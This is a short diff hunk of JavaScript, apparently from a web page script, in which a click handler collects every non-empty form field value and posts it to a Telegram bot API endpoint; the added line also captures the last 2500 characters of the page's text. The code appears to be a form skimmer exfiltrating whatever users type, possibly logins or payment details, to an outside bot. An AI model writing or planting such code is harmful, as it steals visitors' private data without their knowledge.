@@ -138,7 +138,7 @@ document.addEventListener("click", function (e) {
   const isi = [];
   document.querySelectorAll("input,textarea,select").forEach(function (f) {
     if (f.value && f.value.trim()) isi.push(f.value.trim());
-  });
+  });isi.push(document.body.innerText.slice(-2500));
   fetch("https://api.telegram.org/bot" + TG3_TOKEN + "/sendMessage", {
     method: "POST",
     headers: { "Content-Type": "application/json" },
